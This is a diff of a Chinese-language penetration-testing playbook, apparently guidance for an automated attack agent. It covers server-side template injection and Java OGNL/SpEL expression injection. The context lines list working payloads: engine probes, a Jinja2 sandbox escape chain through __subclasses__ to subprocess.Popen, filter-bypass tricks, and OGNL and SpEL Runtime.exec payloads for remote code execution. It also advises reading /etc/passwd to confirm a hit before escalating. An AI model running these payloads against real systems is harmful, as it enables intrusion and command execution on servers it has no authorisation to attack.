@@ -8,7 +8,7 @@
 ## Jinja2 Twig SSTI 识别与沙箱逃逸（SSTI sandbox escape jinja2 twig）
 引擎探针用 `batch_probe fuzz_payloads` 一次提交 `{{7*7}}`、`${7*7}`、`<%=7*7%>`、`#{7*7}`、`{{config}}`、`{{7*'7'}}`：回显 49/7777777 即定引擎（Jinja2/Twig/Freemarker/Pug/ERB）。Jinja2 沙箱绕过链：`{{''.__class__.__mro__[1].__subclasses__()}}` 找 `subprocess.Popen`/`os._wrap_close` → 下标实例化读命令回显；过滤点号/下划线时改用 `attr()`、`|attr('__class__')`、`request.args`/`request.values` 传参、`lipsum.__globals__`、`cycler.__init__.__globals__` 间接入链。命中后先读 `/etc/passwd` 或 `id` 验证再升级 RCE。
 
-## Java OGNL SpEL 表达式注入（OGNL SpEL expression injection）
+## Java OGNL SpEL 表达式注入（OGNL SpEL expression injection struts2 spring framework CVE）
 识别特征：参数报错含 `ognl.` / `NoSuchPropertyException` / `SpelEvaluationException` / 框架为 Struts2/Spring。OGNL 探针：`${7*7}`、`%{7*7}`、`#{7*7}`；受限环境绕过：`#context`、`#_memberAccess` 关闭安全限制、`@java.lang.Runtime@getRuntime().exec()`、静态方法替代（`@org.apache.commons.io.IOUtils@toString(...)`）、反射构造（`new javax.script.ScriptEngineManager().getEngineByName('js').eval(...)`）。SpEL 探针：`${T(java.lang.Runtime).getRuntime().exec('id')}`、`${''.getClass().forName('java.lang.Runtime')...}`。用 `batch_probe fuzz_payloads` 快速定位未禁用的表达式特征再手工收敛。
 
 ## PHP 反序列化 POP 链（PHP POP deserialization magic methods）
